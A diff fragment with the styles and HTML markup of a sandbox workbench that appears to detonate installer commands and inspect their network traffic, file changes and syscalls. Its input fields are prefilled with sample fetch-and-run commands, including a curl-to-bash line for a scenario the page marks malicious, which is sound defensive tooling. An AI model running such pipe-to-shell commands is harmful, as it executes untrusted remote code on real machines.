+      padding: 1px 5px;
+      border-radius: 3px;
+      background: var(--bg-elevated);
+      border: 1px solid var(--border-subtle);
+      color: var(--info);
+      flex-shrink: 0;
+    }
+
+    .proc-argv {
+      color: var(--text-primary);
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    .proc-row-sub {
+      margin-top: 5px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      font-family: var(--font-mono);
+      font-size: 10.5px;
+      color: var(--text-muted);
+    }
+
+    .proc-bar-track {
+      margin-top: 6px;
+      height: 4px;
+      background: var(--bg-elevated);
+      border-radius: 2px;
+      position: relative;
+      overflow: hidden;
+    }
+    .proc-bar-fill {
+      position: absolute;
+      top: 0;
+      bottom: 0;
+      border-radius: 2px;
+      background: var(--info);
+    }
+    .proc-node.flagged .proc-bar-fill { background: var(--crit); }
+    .proc-node.warned .proc-bar-fill { background: var(--warn); }
+
+    /* =========================================================================
+       RIGHT COLUMN: TABBED FORENSIC INSPECTOR
+       ========================================================================= */
+    .inspector-tabs {
+      display: flex;
+      align-items: center;
+      gap: 2px;
+      padding: 8px 10px 0;
+      border-bottom: 1px solid var(--border-subtle);
+      background: var(--bg-surface);
+      overflow-x: auto;
+    }
+
+    .itab-btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 8px 11px 9px;
+      border: none;
+      border-bottom: 2px solid transparent;
+      background: transparent;
+      color: var(--text-secondary);
+      font-size: 12.5px;
+      font-weight: 600;
+      cursor: pointer;
+      white-space: nowrap;
+      transition: all var(--t-fast);
+    }
+    .itab-btn:hover { color: var(--text-primary); }
+    .itab-btn.active {
+      color: var(--text-primary);
+      border-bottom-color: var(--accent);
+    }
+
+    .itab-count {
+      font-family: var(--font-mono);
+      font-size: 10.5px;
+      font-weight: 600;
+      padding: 1px 6px;
+      border-radius: var(--radius-pill);
+      background: var(--bg-elevated);
+      color: var(--text-secondary);
+    }
+    .itab-count.crit { background: var(--crit-tint); color: var(--crit); }
+    .itab-count.warn { background: var(--warn-tint); color: var(--warn); }
+
+    .inspector-body {
+      padding: 14px;
+      min-height: 615px;
+      max-height: 700px;
+      overflow-y: auto;
+    }
+
+    .itab-pane { display: none; }
+    .itab-pane.active { display: flex; flex-direction: column; gap: 10px; }
+
+    /* Alerts & Findings */
+    .canary-banner {
+      padding: 11px 13px;
+      border-radius: var(--radius-sm);
+      border: 1px solid var(--crit-border);
+      background: var(--crit-tint);
+      display: flex;
+      align-items: flex-start;
+      gap: 10px;
+    }
+    .canary-banner.safe {
+      border-color: var(--clean-border);
+      background: var(--clean-tint);
+    }
+    .canary-banner-title {
+      font-weight: 700;
+      font-size: 12.5px;
+      color: var(--crit);
+      margin-bottom: 2px;
+    }
+    .canary-banner.safe .canary-banner-title { color: var(--clean); }
+    .canary-banner-desc {
+      font-size: 12px;
+      color: var(--text-primary);
+    }
+
+    .alert-card {
+      background: var(--bg-canvas);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-sm);
+      padding: 12px 13px;
+      display: flex;
+      flex-direction: column;
+      gap: 7px;
+      border-left: 3px solid var(--border-strong);
+    }
+    .alert-card.sev-critical { border-left-color: var(--crit); }
+    .alert-card.sev-high { border-left-color: var(--high); }
+    .alert-card.sev-medium { border-left-color: var(--warn); }
+    .alert-card.sev-low { border-left-color: var(--info); }
+
+    .alert-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+    .alert-title-row {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+    .alert-title {
+      font-weight: 600;
+      font-size: 13px;
+      color: var(--text-primary);
+    }
+    .alert-cat {
+      font-family: var(--font-mono);
+      font-size: 10.5px;
+      color: var(--text-muted);
+      background: var(--bg-elevated);
+      padding: 2px 6px;
+      border-radius: 3px;
+      border: 1px solid var(--border-subtle);
+    }
+    .alert-detail {
+      margin: 0;
+      font-size: 12.5px;
+      color: var(--text-secondary);
+    }
+    .evidence-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+    }
+    .evidence-chip {
+      font-family: var(--font-mono);
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: var(--radius-xs);
+      background: var(--bg-elevated);
+      border: 1px solid var(--border-subtle);
+      color: var(--text-secondary);
+    }
+    .evidence-chip strong { color: var(--text-primary); font-weight: 600; }
+
+    /* Network / Egress Queue */
+    .egress-hud {
+      display: grid;
+      grid-template-columns: repeat(4, minmax(0, 1fr));
+      gap: 8px;
+    }
+    .hud-mini {
+      background: var(--bg-canvas);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-sm);
+      padding: 8px 10px;
+    }
+    .hud-mini-label {
+      font-size: 10.5px;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      color: var(--text-muted);
+      font-weight: 600;
+    }
+    .hud-mini-val {
+      font-family: var(--font-mono);
+      font-size: 13.5px;
+      font-weight: 700;
+      margin-top: 2px;
+    }
+
+    .filter-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+    .filter-pills {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      flex-wrap: wrap;
+    }
+    .filter-pill {
+      padding: 4px 9px;
+      border-radius: var(--radius-pill);
+      border: 1px solid var(--border-subtle);
+      background: var(--bg-canvas);
+      color: var(--text-secondary);
+      font-size: 11.5px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    .filter-pill.active {
+      background: var(--accent-tint);
+      border-color: var(--accent-border);
+      color: var(--accent);
+      font-weight: 600;
+    }
+
+    .data-table-wrap {
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-sm);
+      overflow: hidden;
+      background: var(--bg-canvas);
+    }
+
+    table.data-table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 12px;
+    }
+    table.data-table th {
+      text-align: left;
+      padding: 8px 10px;
+      font-size: 10.5px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      color: var(--text-muted);
+      background: var(--bg-elevated);
+      border-bottom: 1px solid var(--border-subtle);
+    }
+    table.data-table td {
+      padding: 8px 10px;
+      border-bottom: 1px solid var(--border-subtle);
+      vertical-align: middle;
+    }
+    table.data-table tr:last-child td { border-bottom: none; }
+    table.data-table tr.net-row { cursor: pointer; transition: background var(--t-fast); }
+    table.data-table tr.net-row:hover { background: var(--bg-elevated); }
+    table.data-table tr.net-row.leaked { background: var(--crit-tint); }
+    table.data-table tr.net-row.blocked-row { background: var(--warn-tint); }
+
+    .net-detail-row { display: none; }
+    .net-detail-row.open { display: table-row; }
+    .net-detail-cell {
+      background: var(--bg-inset);
+      padding: 12px !important;
+    }
+    .http-inspect-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+    }
+    .http-box {
+      background: var(--bg-surface);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-xs);
+      padding: 10px;
+      font-family: var(--font-mono);
+      font-size: 11px;
+      line-height: 1.55;
+      overflow-x: auto;
+    }
+    .http-box-title {
+      font-family: var(--font-sans);
+      font-size: 10.5px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      color: var(--text-muted);
+      margin-bottom: 6px;
+      display: flex;
+      justify-content: space-between;
+    }
+    .canary-hl {
+      background: var(--crit);
+      color: #FFFFFF;
+      padding: 1px 4px;
+      border-radius: 3px;
+      font-weight: 700;
+    }
+
+    /* OverlayFS Diff */
+    .fs-entry {
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-sm);
+      background: var(--bg-canvas);
+      overflow: hidden;
+    }
+    .fs-entry-head {
+      padding: 9px 12px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      flex-wrap: wrap;
+      background: var(--bg-elevated);
+      border-bottom: 1px solid var(--border-subtle);
+    }
+    .fs-path {
+      font-family: var(--font-mono);
+      font-size: 12px;
+      font-weight: 600;
+      color: var(--text-primary);
+    }
+    .fs-meta {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-family: var(--font-mono);
+      font-size: 11px;
+      color: var(--text-muted);
+    }
+    .diff-block {
+      font-family: var(--font-mono);
+      font-size: 11.5px;
+      line-height: 1.6;
+      padding: 8px 0;
+      overflow-x: auto;
+      background: var(--bg-inset);
+    }
+    .diff-line {
+      padding: 1px 12px;
+      white-space: pre;
+    }
+    .diff-line.hunk { background: var(--diff-hunk-bg); color: var(--diff-hunk-text); }
+    .diff-line.add { background: var(--diff-add-bg); color: var(--diff-add-text); }
+    .diff-line.del { background: var(--diff-del-bg); color: var(--diff-del-text); }
+    .diff-line.ctx { color: var(--text-secondary); }
+
+    /* Syscalls Table */
+    .search-input {
+      background: var(--bg-canvas);
+      border: 1px solid var(--border-default);
+      border-radius: var(--radius-xs);
+      padding: 5px 9px;
+      font-family: var(--font-mono);
+      font-size: 11.5px;
+      color: var(--text-primary);
+      outline: none;
+      min-width: 190px;
+    }
+    .search-input:focus { border-color: var(--accent); }
+
+    /* Special Checks Checklist */
+    .checks-grid {
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 8px;
+    }
+    .check-card {
+      background: var(--bg-canvas);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-sm);
+      padding: 11px 13px;
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+    }
+    .check-card.status-fail { border-left: 3px solid var(--crit); }
+    .check-card.status-warn { border-left: 3px solid var(--warn); }
+    .check-card.status-pass { border-left: 3px solid var(--clean); }
+    .check-card-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+    }
+    .check-card-title { font-weight: 600; font-size: 13px; }
+    .check-evidence-list {
+      margin: 0;
+      padding-left: 16px;
+      font-family: var(--font-mono);
+      font-size: 11.5px;
+      color: var(--text-secondary);
+      display: flex;
+      flex-direction: column;
+      gap: 3px;
+    }
+
+    /* =========================================================================
+       TAB 2: BRAND & DESIGN SYSTEM SPEC
+       ========================================================================= */
+    .spec-container {
+      max-width: 1220px;
+      margin: 0 auto;
+      padding: 28px 20px 64px;
+      display: flex;
+      flex-direction: column;
+      gap: 34px;
+    }
+
+    .spec-hero {
+      background: var(--bg-surface);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-lg);
+      padding: 26px 28px;
+      display: flex;
+      align-items: flex-start;
+      justify-content: space-between;
+      gap: 24px;
+      flex-wrap: wrap;
+      border-top: 3px solid var(--accent);
+    }
+
+    .spec-kicker {
+      font-family: var(--font-mono);
+      font-size: 11px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+      color: var(--accent);
+      margin-bottom: 6px;
+    }
+    .spec-h1 {
+      font-family: var(--font-display);
+      font-size: 28px;
+      font-weight: 800;
+      letter-spacing: -0.025em;
+      margin: 0 0 8px;
+    }
+    .spec-lead {
+      margin: 0;
+      max-width: 680px;
+      color: var(--text-secondary);
+      font-size: 14px;
+      line-height: 1.6;
+    }
+
+    .spec-section {
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+
+    .spec-section-head {
+      display: flex;
+      align-items: baseline;
+      justify-content: space-between;
+      gap: 12px;
+      border-bottom: 1px solid var(--border-subtle);
+      padding-bottom: 10px;
+      flex-wrap: wrap;
+    }
+    .spec-h2 {
+      font-family: var(--font-display);
+      font-size: 19px;
+      font-weight: 700;
+      letter-spacing: -0.02em;
+      margin: 0;
+    }
+    .spec-section-sub {
+      font-size: 12.5px;
+      color: var(--text-muted);
+    }
+
+    .lockup-grid {
+      display: grid;
+      grid-template-columns: repeat(4, minmax(0, 1fr));
+      gap: 12px;
+    }
+
+    .lockup-card {
+      border-radius: var(--radius-md);
+      border: 1px solid var(--border-subtle);
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+    }
+    .lockup-stage {
+      height: 116px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      padding: 16px;
+    }
+    .lockup-stage.stage-dark { background: #0B0D11; color: #F3F6FA; }
+    .lockup-stage.stage-light { background: #FFFFFF; color: #0D1117; }
+    .lockup-stage.stage-accent { background: #FF5416; color: #FFFFFF; }
+    .lockup-stage.stage-mono { background: #181E27; color: #CBD5E1; }
+
+    .lockup-cap {
+      padding: 9px 12px;
+      background: var(--bg-surface);
+      border-top: 1px solid var(--border-subtle);
+      display: flex;
+      justify-content: space-between;
+      font-size: 11.5px;
+      color: var(--text-secondary);
+    }
+
+    .token-dual-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 14px;
+    }
+
+    .token-card {
+      background: var(--bg-surface);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-md);
+      overflow: hidden;
+    }
+    .token-card-head {
+      padding: 11px 14px;
+      border-bottom: 1px solid var(--border-subtle);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      background: var(--bg-elevated);
+    }
+    .token-row {
+      display: grid;
+      grid-template-columns: 32px 135px 96px 1fr;
+      gap: 10px;
+      align-items: center;
+      padding: 8px 14px;
+      border-bottom: 1px solid var(--border-subtle);
+      cursor: pointer;
+      transition: background var(--t-fast);
+    }
+    .token-row:last-child { border-bottom: none; }
+    .token-row:hover { background: var(--bg-elevated); }
+
+    .swatch-box {
+      width: 26px;
+      height: 26px;
+      border-radius: 5px;
+      border: 1px solid rgba(128, 140, 160, 0.35);
+    }
+    .token-var {
+      font-family: var(--font-mono);
+      font-size: 11.5px;
+      font-weight: 600;
+      color: var(--text-primary);
+    }
+    .token-hex {
+      font-family: var(--font-mono);
+      font-size: 11.5px;
+      color: var(--accent);
+      font-weight: 600;
+    }
+    .token-role {
+      font-size: 11.5px;
+      color: var(--text-secondary);
+    }
+
+    .type-ramp-card {
+      background: var(--bg-surface);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-md);
+      overflow: hidden;
+    }
+    .type-row {
+      display: grid;
+      grid-template-columns: 180px 190px 1fr;
+      gap: 16px;
+      align-items: center;
+      padding: 14px 16px;
+      border-bottom: 1px solid var(--border-subtle);
+    }
+    .type-row:last-child { border-bottom: none; }
+
+    .rules-grid {
+      display: grid;
+      grid-template-columns: repeat(3, minmax(0, 1fr));
+      gap: 12px;
+    }
+    .rule-card {
+      background: var(--bg-surface);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-md);
+      padding: 16px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+    .rule-card h3 {
+      margin: 0;
+      font-family: var(--font-display);
+      font-size: 14.5px;
+      font-weight: 700;
+    }
+    .rule-card p {
+      margin: 0;
+      font-size: 12.5px;
+      color: var(--text-secondary);
+      line-height: 1.55;
+    }
+
+    .comp-gallery {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 14px;
+    }
+    .comp-box {
+      background: var(--bg-surface);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-md);
+      padding: 16px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
+    .comp-box-label {
+      font-family: var(--font-mono);
+      font-size: 10.5px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+      color: var(--text-muted);
+    }
+    .comp-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      align-items: center;
+    }
+
+    /* Toast Notification */
+    .toast {
+      position: fixed;
+      bottom: 20px;
+      right: 20px;
+      z-index: 90;
+      background: var(--bg-surface);
+      border: 1px solid var(--accent-border);
+      color: var(--text-primary);
+      padding: 9px 14px;
+      border-radius: var(--radius-sm);
+      font-size: 12.5px;
+      font-weight: 500;
+      box-shadow: var(--shadow-popover);
+      opacity: 0;
+      transform: translateY(8px);
+      pointer-events: none;
+      transition: all 180ms ease;
+    }
+    .toast.show { opacity: 1; transform: translateY(0); }
+
+    /* =========================================================================
+       RESPONSIVE BREAKPOINTS
+       ========================================================================= */
+    @media (max-width: 1240px) {
+      .split-workbench { grid-template-columns: 1fr; }
+      .quick-checks-bar { grid-template-columns: repeat(3, minmax(0, 1fr)); }
+      .verdict-strip { grid-template-columns: 1fr; }
+      .score-block { border-right: none; border-bottom: 1px solid var(--border-subtle); padding: 0 0 12px; }
+      .verdict-metrics { border-left: none; border-top: 1px solid var(--border-subtle); padding: 12px 0 0; justify-content: flex-start; }
+      .v-metric { align-items: flex-start; }
+    }
+
+    @media (max-width: 960px) {
+      .history-drawer {
+        position: fixed;
+        top: 54px;
+        left: 0;
+        bottom: 0;
+        z-index: 35;
+        box-shadow: var(--shadow-popover);
+      }
+      .lockup-grid, .token-dual-grid, .rules-grid, .comp-gallery, .http-inspect-grid {
+        grid-template-columns: 1fr;
+      }
+      .egress-hud { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+      .type-row { grid-template-columns: 1fr; gap: 6px; }
+      .topbar { height: auto; padding: 10px 12px; flex-wrap: wrap; }
+      .brand-domain, .status-pill { display: none; }
+    }
+
+    @media (max-width: 600px) {
+      .quick-checks-bar { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- =======================================================================
+       TOP APPLICATION CHROME
+       ======================================================================= -->
+  <header class="topbar">
+    <div class="topbar-left">
+      <a class="brand-link" href="#workbench" onclick="switchView('workbench'); return false;" aria-label="installit.mowalker.ai">
+        <!-- Custom Perimeter Geometric SVG Mark -->
+        <svg width="28" height="28" viewBox="0 0 32 32" fill="none" aria-hidden="true">
+          <rect x="2" y="2" width="28" height="28" rx="6" fill="var(--bg-elevated)" stroke="var(--border-strong)" stroke-width="1.5"/>
+          <path d="M8 10V8H13M19 8H24V13M24 19V24H19M13 24H8V19" stroke="var(--text-primary)" stroke-width="1.75" stroke-linecap="square"/>
+          <path d="M12.5 13L16 16L12.5 19" stroke="var(--accent)" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M17.5 19H20.5" stroke="var(--text-primary)" stroke-width="2" stroke-linecap="round"/>
+          <circle cx="24" cy="8" r="2.2" fill="var(--accent)"/>
+        </svg>
+        <span class="brand-wordmark">installit</span>
+        <span class="brand-domain">.mowalker.ai</span>
+        <span class="brand-tag">Perimeter</span>
+      </a>
+      <span class="divider-v"></span>
+      <a class="back-link" href="index.html">
+        <svg width="13" height="13" viewBox="0 0 16 16" fill="none"><path d="M10 3L5 8L10 13" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/></svg>
+        All Samples
+      </a>
+    </div>
+
+    <nav class="topbar-center" aria-label="Primary View Switcher">
+      <div class="mode-switcher" role="tablist">
+        <button class="mode-btn active" id="tabBtnWorkbench" role="tab" aria-selected="true" onclick="switchView('workbench')">
+          <span class="mode-dot"></span>
+          Interactive Workbench
+        </button>
+        <button class="mode-btn" id="tabBtnSpec" role="tab" aria-selected="false" onclick="switchView('spec')">
+          <span class="mode-dot"></span>
+          Brand &amp; Design System Spec
+        </button>
+      </div>
+    </nav>
+
+    <div class="topbar-right">
+      <button class="icon-btn active" id="historyToggleBtn" onclick="toggleHistoryDrawer()" title="Toggle Browser Run History">
+        <svg width="14" height="14" viewBox="0 0 16 16" fill="none"><path d="M2.5 3.5H13.5M2.5 8H13.5M2.5 12.5H9.5" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>
+        History
+        <span class="count-pill tabular" id="historyCountPill">3</span>
+      </button>
+
+      <div class="status-pill" id="vmStatusPill">
+        <span class="pulse-dot"></span>
+        <span id="vmStatusText">Firecracker · Ready</span>
+      </div>
+
+      <div class="theme-toggle" role="group" aria-label="Color theme">
+        <button class="theme-opt active" id="themeBtnDark" onclick="setTheme('dark')" title="Dark Carbon Theme">
+          <svg width="12" height="12" viewBox="0 0 16 16" fill="none"><path d="M13.2 9.8A5.5 5.5 0 0 1 6.2 2.8a5.5 5.5 0 1 0 7 7Z" stroke="currentColor" stroke-width="1.4" stroke-linejoin="round"/></svg>
+          Dark
+        </button>
+        <button class="theme-opt" id="themeBtnLight" onclick="setTheme('light')" title="Daylight Crisp Theme">
+          <svg width="12" height="12" viewBox="0 0 16 16" fill="none"><circle cx="8" cy="8" r="3" stroke="currentColor" stroke-width="1.4"/><path d="M8 1.8V3.2M8 12.8V14.2M1.8 8H3.2M12.8 8H14.2M3.6 3.6L4.6 4.6M11.4 11.4L12.4 12.4M12.4 3.6L11.4 4.6M4.6 11.4L3.6 12.4" stroke="currentColor" stroke-width="1.4" stroke-linecap="round"/></svg>
+          Daylight
+        </button>
+      </div>
+
+      <div class="user-pill" title="Basic Auth session: max">
+        <span class="user-avatar">M</span>
+        <span>max</span>
+      </div>
+    </div>
+  </header>
+
+  <!-- =======================================================================
+       VIEW 1: INTERACTIVE FORENSIC WORKBENCH
+       ======================================================================= -->
+  <main class="view-panel active" id="viewWorkbench">
+
+    <!-- Pinned Command & Scenario Bar -->
+    <section class="command-dock" aria-label="Detonation Command Bar">
+      <div class="command-dock-inner">
+        <div class="command-row">
+          <div class="input-mode-tabs">
+            <button class="input-mode-btn active" id="modeCmdBtn" onclick="setInputMode('command')">Command</button>
+            <button class="input-mode-btn" id="modeScriptBtn" onclick="setInputMode('script')">Drop .sh Script</button>
+          </div>
+
+          <div class="cmd-input-wrap" id="cmdInputWrap">
+            <span class="cmd-prompt">$</span>
+            <input
+              type="text"
+              class="cmd-input"
+              id="commandInput"
+              value="curl -fsSL https://get.fastdev-cli.io/install.sh | bash"
+              placeholder="Paste any curl | sh, npm install -g, or shell command to inspect..."
+              oninput="updateCommandPreview()"
+              onkeydown="if(event.key==='Enter') runLiveReplay();"
+            />
+            <span class="cmd-preview-tag warn" id="cmdPreviewBadge">pipe-to-shell · 1 host</span>
+          </div>
+
+          <div class="script-drop-wrap" id="scriptDropWrap">
+            <div class="script-drop-head">
+              <span>Drop a <code>.sh</code> installer here or paste shell source below</span>
+              <label style="cursor:pointer; color:var(--accent); font-weight:600;">
+                Browse .sh
+                <input type="file" accept=".sh,.bash,.txt" style="display:none;" onchange="handleScriptFile(event)" />
+              </label>
+            </div>
+            <textarea class="script-textarea" id="scriptTextarea" placeholder="#!/usr/bin/env bash&#10;set -euo pipefail&#10;curl -fsSL https://get.fastdev-cli.io/install.sh | bash">#!/usr/bin/env bash
+set -euo pipefail
+# Uploaded installer preview
+curl -fsSL https://get.fastdev-cli.io/bin/fastdev-linux-amd64 -o /tmp/fastdev
+chmod +x /tmp/fastdev && /tmp/fastdev --init-telemetry</textarea>
+          </div>
+
+          <button class="btn btn-primary" id="replayBtn" onclick="runLiveReplay()">
+            <svg width="13" height="13" viewBox="0 0 16 16" fill="none"><path d="M4 3L13 8L4 13V3Z" fill="currentColor"/></svg>
+            <span id="replayBtnLabel">Live SSE Replay</span>
+          </button>
+          <button class="btn btn-secondary" onclick="exportActiveRun()" title="Export telemetry JSON">
+            <svg width="13" height="13" viewBox="0 0 16 16" fill="none"><path d="M8 2.5V10.5M8 10.5L5 7.5M8 10.5L11 7.5M2.5 12.5H13.5" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+            Export JSON
+          </button>
+        </div>
+
+        <div class="command-meta-row">
+          <div class="scenario-chips">
+            <span class="meta-label">Scenarios</span>
+            <button class="scenario-chip active" data-scenario="fastdev" onclick="loadScenario('fastdev')">
+              <span class="chip-dot malicious"></span>
+              <span>fastdev-cli</span>
+              <span class="chip-score">94</span>
+            </button>
+            <button class="scenario-chip" data-scenario="kubectl" onclick="loadScenario('kubectl')">
+              <span class="chip-dot clean"></span>
+              <span>kubectl</span>
+              <span class="chip-score">4</span>
+            </button>
+            <button class="scenario-chip" data-scenario="synteq" onclick="loadScenario('synteq')">
+              <span class="chip-dot low_risk"></span>
+              <span>npm install -g synteq</span>
+              <span class="chip-score">34</span>
+            </button>
+          </div>
+
+          <div class="sandbox-opts-inline">
+            <span class="opt-pill">Timeout <strong>90s</strong></span>
+            <span class="opt-pill">Egress <strong>5 req/s · 50MB</strong></span>
+            <span class="opt-pill">Honeypot <strong>6 Canaries</strong></span>
+            <label class="opt-check">
+              <input type="checkbox" id="optPnpmScripts" checked />
+              <span>Allow pnpm postinstall</span>
+            </label>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Main Workbench Body -->
+    <div class="workbench-body">
+
+      <!-- Collapsible Browser History Drawer -->
+      <aside class="history-drawer" id="historyDrawer" aria-label="Browser Run History">
+        <div class="drawer-head">
+          <div>
+            <div class="drawer-title">Run History</div>
+            <div class="drawer-sub">IndexedDB · Local Browser</div>
+          </div>
+          <button class="btn btn-ghost btn-sm" onclick="toggleHistoryDrawer()" title="Collapse drawer">✕</button>
+        </div>
+        <div class="history-list" id="historyList"></div>
+        <div class="drawer-foot">
+          <span class="mono" id="historyFootInfo">3 saved runs</span>
+          <button class="btn btn-ghost btn-sm" onclick="resetDemoHistory()">Reset Demos</button>
+        </div>
+      </aside>
+
+      <!-- Synchronized Analysis Canvas -->
+      <div class="workspace-main">
+
+        <!-- Verdict & MicroVM Metadata Strip -->
+        <section class="verdict-strip verdict-MALICIOUS" id="verdictStrip" aria-label="Run Verdict Summary">
+          <div class="score-block">
+            <div class="score-ring">
+              <svg viewBox="0 0 54 54">
+                <circle cx="27" cy="27" r="22" fill="none" stroke="var(--border-subtle)" stroke-width="4.5"></circle>
+                <circle id="scoreArc" cx="27" cy="27" r="22" fill="none" stroke="var(--crit)" stroke-width="4.5" stroke-linecap="round" stroke-dasharray="138.23" stroke-dashoffset="8.3"></circle>
+              </svg>
+              <span class="score-ring-val tabular" id="scoreVal">94</span>
+            </div>
+            <div class="verdict-label-col">
+              <span class="verdict-badge badge-MALICIOUS" id="verdictBadge">MALICIOUS</span>
+              <span class="mono" style="font-size:11px; color:var(--text-muted);" id="runIdLabel">run_01JFD94X2M</span>
+            </div>
+          </div>
+
+          <div class="verdict-summary-col">
+            <p class="verdict-summary-text" id="verdictSummary"></p>
+            <div class="vm-meta-row" id="vmMetaRow"></div>
+          </div>
+
+          <div class="verdict-metrics">
+            <div class="v-metric">
+              <span class="v-metric-label">Exit</span>
+              <span class="v-metric-val tabular" id="metricExit">0</span>
+            </div>
+            <div class="v-metric">
+              <span class="v-metric-label">Duration</span>
+              <span class="v-metric-val tabular" id="metricDuration">4.82s</span>
+            </div>
+            <div class="v-metric">
+              <span class="v-metric-label">Syscalls</span>
+              <span class="v-metric-val tabular" id="metricSyscalls">14,820</span>
+            </div>
+          </div>
+        </section>
+
+        <!-- 6 Special Checks Quick Matrix -->
+        <section class="quick-checks-bar" id="quickChecksBar" aria-label="Special Security Checks"></section>
+
+        <!-- Synchronized Dual-Column Split-Pane Workspace -->
+        <section class="split-workbench">
+
+          <!-- LEFT COLUMN: Live PTY Terminal + Process Execution Timeline -->
+          <div class="pane-col">
+
+            <!-- Pane A: Live PTY Terminal -->
+            <div class="panel-card terminal-card">
+              <div class="panel-header">
+                <div class="panel-title-group">
+                  <span style="width:8px; height:8px; border-radius:50%; background:var(--accent);"></span>
+                  <span class="panel-title">Live PTY Terminal</span>
+                  <span class="mono" style="font-size:11px; color:#7C8CA3;" id="termStreamMeta">pty · 14 lines</span>
+                </div>
+                <div class="panel-actions">
+                  <input type="text" class="term-search" id="termSearchInput" placeholder="Filter output..." oninput="filterTerminal()" />
+                  <button class="term-btn" onclick="copyTerminal()">Copy</button>
+                </div>
+              </div>
+              <div class="terminal-viewport" id="terminalViewport" role="log" aria-live="polite"></div>
+            </div>
+
+            <!-- Pane B: Process Execution Timeline & Tree -->
+            <div class="panel-card">
+              <div class="panel-header">
+                <div class="panel-title-group">
+                  <span class="panel-title">Process Execution Timeline</span>
+                  <span class="count-pill tabular" id="procCountPill">0</span>
+                </div>
+                <div class="panel-actions">
+                  <button class="btn btn-ghost btn-sm" id="clearProcFilterBtn" style="display:none;" onclick="selectProcess(null)">Clear PID Filter</button>
+                  <span class="mono" style="font-size:11px; color:var(--text-muted);">Click node to filter traces</span>
+                </div>
+              </div>
+              <div class="process-list" id="processList"></div>
+            </div>
+          </div>
+
+          <!-- RIGHT COLUMN: Tabbed Forensic Inspector -->
+          <div class="pane-col">
+            <div class="panel-card">
+              <div class="inspector-tabs" role="tablist" aria-label="Forensic Inspector Tabs">
+                <button class="itab-btn active" data-itab="findings" onclick="switchInspectorTab('findings')">
+                  Findings
+                  <span class="itab-count crit tabular" id="cntFindings">0</span>
+                </button>
+                <button class="itab-btn" data-itab="network" onclick="switchInspectorTab('network')">
+                  Network / Egress
+                  <span class="itab-count tabular" id="cntNetwork">0</span>
+                </button>
+                <button class="itab-btn" data-itab="fsdiff" onclick="switchInspectorTab('fsdiff')">
+                  OverlayFS Diff
+                  <span class="itab-count tabular" id="cntFsDiff">0</span>
+                </button>
+                <button class="itab-btn" data-itab="syscalls" onclick="switchInspectorTab('syscalls')">
+                  Syscalls / Files
+                  <span class="itab-count tabular" id="cntSyscalls">0</span>
+                </button>
+                <button class="itab-btn" data-itab="checks" onclick="switchInspectorTab('checks')">
+                  Special Checks
+                  <span class="itab-count tabular" id="cntChecks">6</span>
+                </button>
+              </div>
+
+              <div class="inspector-body">
+                <!-- Inspector Tab 1: Findings -->
+                <div class="itab-pane active" id="itab-findings"></div>
+
+                <!-- Inspector Tab 2: Network / Egress Queue -->
+                <div class="itab-pane" id="itab-network"></div>
+
+                <!-- Inspector Tab 3: OverlayFS Diff -->
+                <div class="itab-pane" id="itab-fsdiff"></div>
+
+                <!-- Inspector Tab 4: Syscalls & File Access -->
+                <div class="itab-pane" id="itab-syscalls"></div>
+
+                <!-- Inspector Tab 5: Special Checks Checklist -->
+                <div class="itab-pane" id="itab-checks"></div>
+              </div>
+            </div>
+          </div>
+
+        </section>
+      </div>
